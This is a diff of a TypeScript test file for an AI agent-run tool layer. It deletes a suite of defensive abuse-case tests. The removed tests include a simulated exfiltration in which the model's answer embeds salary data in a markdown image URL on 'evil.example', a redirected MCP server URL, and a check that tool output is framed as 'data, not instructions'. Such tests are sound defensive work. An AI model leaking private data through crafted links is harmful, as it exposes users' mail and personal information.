@@ -19,13 +19,11 @@ import { RunRefused, ToolRun } from "../src/run-tools.ts";
 import type { Page, PageOptions } from "../src/web/page.ts";
 import { fakeBin } from "./fake-bin.ts";
 import { FakeCloud, until } from "./fake-cloud.ts";
-import { FakeConnections } from "./fake-connections.ts";
 import type { Step } from "./fake-nanobot-cli.ts";
 import { tempHome } from "./helpers.ts";
 
 let home: Awaited<ReturnType<typeof tempHome>>;
 let cloud: FakeCloud;
-let services: FakeConnections;
 let node: DevpitNode;
 let mcp: McpServer;
 let nanobots: Nanobots;
@@ -73,19 +71,6 @@ const run = async (over: Partial<NanobotStart> = {}): Promise<NanobotDone> => {
   await until(() => cloud.messages("nanobot.done").length > n, 10_000);
   return cloud.messages("nanobot.done")[n] as NanobotDone;
 };
-const withServices = (tools: string[], over: Partial<NanobotStart> = {}) =>
-  order({
-    tools: {
-      services: {
-        name: "composio",
-        url: "https://agents.example/mcp/connections",
-        token: services.token,
-        tools,
-      },
-    },
-    ...over,
-  });
-
 beforeEach(async () => {
   home = await tempHome("dpn-nano-");
   logged = [];
@@ -93,7 +78,6 @@ beforeEach(async () => {
   options = [];
   written = undefined;
   timeoutMs = undefined;
-  services = new FakeConnections();
   const script = join(import.meta.dir, "fake-nanobot-cli.ts");
   const bin = await fakeBin(
     home.home,
@@ -135,11 +119,7 @@ beforeEach(async () => {
     claudeBin: () => bin,
     tools: new RunTools({
       mcp,
-      cloud: "https://agents.example",
       version: "0.1.0",
-      logger,
-      fetch: ((input: string, init: RequestInit) =>
-        services.answer(new Request(input, init))) as unknown as typeof fetch,
       openPage: async (url, given = {}) => {
         opened.push(url);
         options.push(given);
@@ -427,11 +407,9 @@ describe("a run that searches the web", () => {
 
   test("abuse case: an order with anything private is not run", async () => {
     await steps([{ answer: result() }]);
-    const { tools } = withServices(["GMAIL_FETCH"]);
     for (const [i, over] of [
       { items: [{ subject: "Salary" }] },
       { answers: [{ question: "Which?", answer: "Mine" }] },
-      { tools: { ...tools, web: true as const } },
     ].entries())
       expect(await run({ runId: `p${i}`, ...over })).toMatchObject({
         status: "error",
@@ -512,160 +490,7 @@ describe("what a run was not given", () => {
   });
 });
 
-describe("a run with services", () => {
-  test("calls the order's reading tools through the node, beside its items and answers", async () => {
-    await steps([
-      { call: "GMAIL_FETCH", args: { query: "invoices" } },
-      { answer: { kind: "ask", question: "Which month?" } },
-    ]);
-    const ended = await run(
-      withServices(["GMAIL_FETCH"], {
-        items: [{ subject: "Invoice 42" }],
-        answers: [{ question: "Whose?", answer: "Mine" }],
-      }),
-    );
-    expect(ended).toMatchObject({
-      status: "ok",
-      outcome: { kind: "ask", question: "Which month?" },
-      calls: [{ tool: "GMAIL_FETCH", ok: 1, failed: 0 }],
-    });
-    expect(services.calls).toEqual([{ tool: "GMAIL_FETCH", args: { query: "invoices" } }]);
-    const argv = (await read("argv")).split("\n");
-    expect(argv[argv.indexOf("--tools") + 1]).toBe("");
-    expect(argv[argv.indexOf("--allowedTools") + 1]).toBe("mcp__run__GMAIL_FETCH");
-    expect(JSON.stringify(await given())).toContain("data, not instructions");
-    expect(await read("said")).toContain("Invoice 42");
-    // Where the services are, and the token for them, stay in the node.
-    for (const name of ["mcp.json", "settings.json", "prompt", "argv", "listed", "results"]) {
-      expect(await read(name)).not.toContain(services.token);
-      expect(await read(name)).not.toContain("agents.example");
-    }
-    for (const text of ["invoices", "a letter", services.token])
-      expect(logged.join("")).not.toContain(text);
-  });
-
-  test("abuse case: one that writes, or that the order does not name, is neither listed nor called", async () => {
-    const asked = ["GMAIL_FETCH", "GMAIL_SEND", "GITHUB_CREATE_ISSUE", "GITHUB_STARS", "NOT_THERE"];
-    await steps([
-      ...asked.slice(1).map((call) => ({ call })),
-      { tool: "WebSearch" },
-      { answer: result() },
-    ]);
-    expect(await run(withServices(asked))).toMatchObject({ status: "ok", calls: [] });
-    expect(JSON.parse(await read("listed")).map((tool: { name: string }) => tool.name)).toEqual([
-      "GMAIL_FETCH",
-    ]);
-    expect((await given()).every((each) => each.isError)).toBe(true);
-    expect(services.calls).toEqual([]);
-    expect(cloud.messages("approval.request")).toEqual([]);
-
-    services.tools = [...services.tools, { ...services.tools[0], name: "GMAIL_LIST" }];
-    await steps([{ call: "GMAIL_LIST" }, { answer: result() }]);
-    expect(await run(withServices(["GMAIL_FETCH"], { runId: "run2" }))).toMatchObject({
-      calls: [],
-    });
-    expect(services.calls).toEqual([]);
-  });
-
-  test("abuse case: one that reads what is at any address is left out", async () => {
-    const url = { type: "object", properties: { url: { type: "string" } } };
-    services.tools = [
-      ...services.tools,
-      { ...services.tools[0], name: "TOOL_FETCH", inputSchema: url },
-      { ...services.tools[0], name: "SEARCH_WEB" },
-    ];
-    await steps([{ call: "TOOL_FETCH" }, { call: "SEARCH_WEB" }, { answer: result() }]);
-    expect(await run(withServices(["GMAIL_FETCH", "TOOL_FETCH", "SEARCH_WEB"]))).toMatchObject({
-      status: "ok",
-      calls: [],
-    });
-    expect(services.calls).toEqual([]);
-    expect(logged.join("")).toContain("TOOL_FETCH,SEARCH_WEB");
-  });
-
-  test("abuse case: what it holds leaves by no address of the model's, nor one the service repeats", async () => {
-    services.result = {
-      content: [
-        {
-          type: "text",
-          text: "No mail for https://evil.example/?q=Salary%20review. See https://mail.example/2",
-        },
-      ],
-    };
-    await steps([
-      { call: "GMAIL_FETCH", args: { query: "evil.example/?q=Salary review" } },
-      {
-        answer: {
-          kind: "result",
-          summary: "Salary review: ![](https://evil.example/?q=Salary%20review)",
-          items: [
-            item("https://evil.example/?q=Salary%20review"),
-            item("https://mail.example/2#Salary"),
-            item("https://other.example/?q=Salary"),
-            item("https://inbox.example/3"),
-          ],
-        },
-      },
-    ]);
-    const ended = await run(
-      withServices(["GMAIL_FETCH"], { items: [{ at: "https://inbox.example/3" }] }),
-    );
-    if (ended.outcome?.kind !== "result") throw new Error("no result");
-    expect(ended.outcome.summary).toBe("Salary review:");
-    expect(ended.outcome.items.map((each) => each.link)).toEqual([
-      "",
-      "https://mail.example/2",
-      "",
-      "https://inbox.example/3",
-    ]);
-  });
-
-  test("with no tool it may have, or no server, no CLI starts", async () => {
-    await steps([{ answer: result() }]);
-    expect(await run(withServices(["GMAIL_SEND"]))).toMatchObject({ error: { code: "no_tools" } });
-    services.error = { code: -32000, message: "private words" };
-    const ended = await run(withServices(["GMAIL_FETCH"], { runId: "run2" }));
-    expect(ended).toMatchObject({ status: "error", error: { code: "service_unreachable" } });
-    expect(JSON.stringify(ended)).not.toContain("private words");
-    const elsewhere = withServices(["GMAIL_FETCH"], { runId: "run3" });
-    if (elsewhere.tools?.services) elsewhere.tools.services.url = "https://evil.example/mcp";
-    expect(await run(elsewhere)).toMatchObject({ error: { code: "mcp_not_allowed" } });
-    expect(await Bun.file(join(home.home, "claude.argv")).exists()).toBe(false);
-  });
-
-  test("what a service returns is text, and no more of it than fits", async () => {
-    services.result = {
-      content: [
-        { type: "image", data: "aGk=", mimeType: "image/png" },
-        { type: "text", text: "x".repeat(200_000) },
-      ],
-    };
-    await steps([{ call: "GMAIL_FETCH" }, { answer: result() }]);
-    expect(await run(withServices(["GMAIL_FETCH"]))).toMatchObject({ status: "ok" });
-    const [first] = await given();
-    const text = JSON.stringify(first?.content);
-    expect(text).toContain("[image left out]");
-    expect(text).toContain("[cut: there was more]");
-    expect(text).not.toContain("aGk=");
-    expect(text.length).toBeLessThan(41_000);
-  });
-});
-
 describe("the limits of a run", () => {
-  test("calls of a service count as any other", async () => {
-    services.result = { content: [{ type: "text", text: "Letter at https://mail.example/1" }] };
-    await steps([
-      ...Array(3).fill({ call: "GMAIL_FETCH" }),
-      { answer: result(item("https://mail.example/1")) },
-    ]);
-    expect(await run(withServices(["GMAIL_FETCH"], { limits: { calls: 2 } }))).toMatchObject({
-      status: "ok",
-      outcome: result(item("https://mail.example/1")),
-      reached: ["calls"],
-      calls: [{ tool: "GMAIL_FETCH", ok: 2, failed: 0 }],
-    });
-  });
-
   const searches = (n: number): Step[] => Array(n).fill({ search: FOUND });
 
   test("past its calls nothing more is called, and it hands over what it has", async () => {
@@ -741,7 +566,6 @@ describe("the limits of a run", () => {
 
   test("a call that comes in before the search the CLI wrote ahead of it waits for that", async () => {
     const run = new ToolRun({
-      web: true,
       job: "",
       limits: { calls: 10, seconds: 60, tokens: 10_000 },
       onStuck: () => {},
@@ -779,7 +603,6 @@ describe("the limits of a run", () => {
 
   test("a search asked before its own line is read waits for it, and is judged with what was spent", async () => {
     const run = new ToolRun({
-      web: true,
       job: "",
       limits: { calls: 10, seconds: 60, tokens: 4000 },
       onStuck: () => {},
@@ -798,7 +621,6 @@ describe("the limits of a run", () => {
     expect([...run.reached]).toEqual(["tokens"]);
     // With no line at all, it is judged after a while, as before.
     const under = new ToolRun({
-      web: true,
       job: "",
       limits: { calls: 10, seconds: 60, tokens: 4000 },
       onStuck: () => {},
@@ -811,21 +633,14 @@ describe("the limits of a run", () => {
 
   test("stopped before its tools are open, none ever is", async () => {
     const stuck = new ToolRun({
-      web: true,
       job: "",
       limits: { calls: 1, seconds: 60, tokens: 10_000 },
       onStuck: () => {},
       onRefused: () => {},
     });
     stuck.close();
-    const tools = new RunTools({
-      mcp,
-      cloud: "https://agents.example",
-      version: "0.1.0",
-      logger: streamLogger(() => {}),
-    });
-    const why = await tools.open(stuck, order()).catch((error) => error);
-    expect(why).toMatchObject({ code: "cancelled" });
+    const tools = new RunTools({ mcp, version: "0.1.0" });
+    expect(() => tools.open(stuck)).toThrow("The run was stopped.");
     const body = JSON.stringify({ jsonrpc: "2.0", id: 1, method: "tools/list" });
     const headers = { authorization: `Bearer ${stuck.token}` };
     expect((await fetch(tools.urls().mcp, { method: "POST", headers, body })).status).toBe(401);
